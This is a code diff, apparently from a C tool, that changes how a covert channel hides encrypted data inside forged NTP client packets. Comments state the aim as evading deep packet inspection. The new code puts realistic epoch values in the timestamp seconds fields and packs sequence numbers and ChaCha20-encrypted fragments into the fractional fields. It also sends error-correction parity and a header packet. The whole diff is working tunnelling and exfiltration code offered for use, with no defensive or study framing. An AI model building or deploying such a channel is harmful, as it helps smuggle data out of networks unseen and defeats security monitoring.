@@ -18,8 +18,11 @@
 // =======================
 //   CONFIGURATION
 // =======================
-#define FRAGMENT_DATA_SIZE  28      // bytes of data per NTP packet (32B payload - 4B seq header)
-#define PAYLOAD_SIZE        32      // total usable bytes in NTP timestamps (4 fields × 8B)
+// DPI evasion: timestamp seconds carry realistic NTP epoch values,
+// data hides in the 4 fractional-second fields (4×4B = 16B usable).
+// Layout per packet: [4B seq in frac0][12B encrypted data in frac1-3]
+#define FRAGMENT_DATA_SIZE  12      // bytes of data per NTP packet
+#define PAYLOAD_SIZE        16      // usable bytes in fraction fields (4 × 4B)
 #define BLOCK_K             16      // data fragments per FEC block
 #define BLOCK_M              5      // parity fragments per FEC block (31% overhead, handles 10% loss + retx)
 #define MAX_RETRANS          3      // max feedback/retransmit cycles
@@ -278,28 +281,52 @@ static void InitNtpSocket(void) {
 // =======================
 //   NTP PACKET BUILDING
 // =======================
-// We use all 4 timestamp fields (Reference, Originate, Receive, Transmit) = 32 bytes payload.
-// Layout: [NTP header 8 bytes][Ref ID 4 bytes][Ref TS 8B][Orig TS 8B][Recv TS 8B][Xmit TS 8B]
-// Payload bytes go into offsets 16..47 (the 4 timestamp fields).
+// NTP packet: 48 bytes
+//   [0]      LI|VN|Mode  [1] Stratum  [2] Poll  [3] Precision
+//   [4-7]    Root Delay   [8-11] Root Dispersion  [12-15] Ref ID
+//   [16-19]  Ref TS sec   [20-23] Ref TS frac
+//   [24-27]  Orig TS sec  [28-31] Orig TS frac
+//   [32-35]  Recv TS sec  [36-39] Recv TS frac
+//   [40-43]  Xmit TS sec  [44-47] Xmit TS frac
+//
+// DPI camouflage: seconds fields get realistic NTP epoch values,
+// fraction fields carry our data: [4B seq][12B encrypted fragment].
 
-static void BuildNTPHeader(uint8_t pkt[48]) {
+// NTP epoch offset: seconds between 1900-01-01 and 1970-01-01
+#define NTP_EPOCH_OFFSET 2208988800UL
+
+static uint32_t ntp_now_seconds(void) {
+    return (uint32_t)(time(NULL) + NTP_EPOCH_OFFSET);
+}
+
+static void write_be32(uint8_t *dst, uint32_t v) {
+    dst[0] = (v >> 24) & 0xFF; dst[1] = (v >> 16) & 0xFF;
+    dst[2] = (v >> 8) & 0xFF;  dst[3] = v & 0xFF;
+}
+
+static void BuildNTPPacket(uint8_t pkt[48], const uint8_t payload[PAYLOAD_SIZE]) {
     memset(pkt, 0, 48);
     // LI=0, VN=3, Mode=3 (client)
     pkt[0] = (0 << 6) | (3 << 3) | 3;
-    // Stratum 2-4
     pkt[1] = (uint8_t)(2 + (rand() % 3));
-    // Poll 6-10
     pkt[2] = (uint8_t)(6 + (rand() % 5));
-    // Precision -10..-20
     pkt[3] = (uint8_t)(-(10 + (rand() % 11)) & 0xFF);
-    // Ref ID: occasionally randomize
-    if (rand() % 10 == 0)
-        for (int i = 0; i < 4; i++) pkt[12 + i] = rand() & 0xFF;
-}
 
-// Pack 32 bytes of payload into the 4 timestamp fields (offsets 16-47)
-static void PackPayloadIntoNTP(uint8_t pkt[48], const uint8_t payload[PAYLOAD_SIZE]) {
-    memcpy(pkt + 16, payload, PAYLOAD_SIZE);
+    // realistic seconds in all 4 timestamp fields
+    uint32_t base = ntp_now_seconds();
+    // Ref TS: a few seconds in the past
+    write_be32(pkt + 16, base - (2 + rand() % 10));
+    // Orig TS: very recent
+    write_be32(pkt + 24, base - (rand() % 2));
+    // Recv TS: zero (normal for client request)
+    // Xmit TS: now
+    write_be32(pkt + 40, base);
+
+    // fraction fields carry our payload (16 bytes into 4 × 4B fractions)
+    memcpy(pkt + 20, payload,      4);  // Ref frac
+    memcpy(pkt + 28, payload + 4,  4);  // Orig frac
+    memcpy(pkt + 36, payload + 8,  4);  // Recv frac
+    memcpy(pkt + 44, payload + 12, 4);  // Xmit frac
 }
 
 static int SendRawNTP(const char *ip, int port, const uint8_t pkt[48]) {
@@ -313,52 +340,38 @@ static int SendRawNTP(const char *ip, int port, const uint8_t pkt[48]) {
 // =======================
 //   SEND DATA FRAGMENT
 // =======================
-// Payload layout (32 bytes):
-//   [0..3]   = sequence number (big-endian, plaintext — receiver needs it to build nonce)
-//   [4..31]  = encrypted fragment data (28 bytes, ChaCha20 with nonce=seq)
+// Payload layout (16 bytes, in fraction fields):
+//   [0..3]   = sequence number (big-endian, plaintext)
+//   [4..15]  = encrypted fragment data (12 bytes, ChaCha20 with nonce=seq)
 
 static int SendDataFragment(const char *ip, int port, uint32_t seq,
                             const uint8_t *fragData, int fragLen) {
     uint8_t payload[PAYLOAD_SIZE] = {0};
 
-    // seq in plaintext (first 4 bytes)
-    payload[0] = (seq >> 24) & 0xFF;
-    payload[1] = (seq >> 16) & 0xFF;
-    payload[2] = (seq >> 8)  & 0xFF;
-    payload[3] =  seq        & 0xFF;
+    write_be32(payload, seq);
 
-    // copy fragment data into payload[4..31], zero-padded if short
     int cpLen = MIN(fragLen, FRAGMENT_DATA_SIZE);
     if (cpLen > 0) memcpy(payload + 4, fragData, cpLen);
 
-    // encrypt payload[4..31] with ChaCha20(key, nonce=seq)
     uint8_t nonce[12];
     seq_to_nonce(seq, nonce);
     chacha20_crypt(g_key, nonce, payload + 4, FRAGMENT_DATA_SIZE);
 
     uint8_t pkt[48];
-    BuildNTPHeader(pkt);
-    PackPayloadIntoNTP(pkt, payload);
+    BuildNTPPacket(pkt, payload);
     return SendRawNTP(ip, port, pkt);
 }
 
 // =======================
 //   SEND FEC FRAGMENT
 // =======================
-// FEC seq = 0x80000000 | (block_index * BLOCK_M + parity_index)
-// Same payload layout: [0..3] = fec_seq, [4..31] = encrypted parity data
-// Nonce for FEC uses the fec_seq directly (high bit set, no collision with data seqs)
 
 static int SendFECFragment(const char *ip, int port, uint32_t block_idx, uint32_t parity_idx,
                            const uint8_t *parityData) {
     uint32_t fec_seq = 0x80000000u | (block_idx * BLOCK_M + parity_idx);
     uint8_t payload[PAYLOAD_SIZE] = {0};
 
-    payload[0] = (fec_seq >> 24) & 0xFF;
-    payload[1] = (fec_seq >> 16) & 0xFF;
-    payload[2] = (fec_seq >> 8)  & 0xFF;
-    payload[3] =  fec_seq        & 0xFF;
-
+    write_be32(payload, fec_seq);
     memcpy(payload + 4, parityData, FRAGMENT_DATA_SIZE);
 
     uint8_t nonce[12];
@@ -366,35 +379,23 @@ static int SendFECFragment(const char *ip, int port, uint32_t block_idx, uint32_
     chacha20_crypt(g_key, nonce, payload + 4, FRAGMENT_DATA_SIZE);
 
     uint8_t pkt[48];
-    BuildNTPHeader(pkt);
-    PackPayloadIntoNTP(pkt, payload);
+    BuildNTPPacket(pkt, payload);
     return SendRawNTP(ip, port, pkt);
 }
 
 // =======================
 //   SEND HEADER PACKET
 // =======================
-// Header: seq = 0xFFFFFFFF (reserved), payload[4..7] = total_fragments, payload[8..11] = total_size
-// Not encrypted (receiver needs it to bootstrap)
+// Header: seq = 0xFFFFFFFF, payload[4..7] = total_fragments, payload[8..11] = total_size
 
 static int SendHeader(const char *ip, int port, uint32_t totalFrags, uint32_t totalSize) {
     uint8_t payload[PAYLOAD_SIZE] = {0};
-    // marker seq
-    payload[0] = payload[1] = payload[2] = payload[3] = 0xFF;
-    // total fragments
-    payload[4] = (totalFrags >> 24) & 0xFF;
-    payload[5] = (totalFrags >> 16) & 0xFF;
-    payload[6] = (totalFrags >> 8)  & 0xFF;
-    payload[7] =  totalFrags        & 0xFF;
-    // total compressed size
-    payload[8]  = (totalSize >> 24) & 0xFF;
-    payload[9]  = (totalSize >> 16) & 0xFF;
-    payload[10] = (totalSize >> 8)  & 0xFF;
-    payload[11] =  totalSize        & 0xFF;
+    write_be32(payload, 0xFFFFFFFF);
+    write_be32(payload + 4, totalFrags);
+    write_be32(payload + 8, totalSize);
 
     uint8_t pkt[48];
-    BuildNTPHeader(pkt);
-    PackPayloadIntoNTP(pkt, payload);
+    BuildNTPPacket(pkt, payload);
     return SendRawNTP(ip, port, pkt);
 }
 
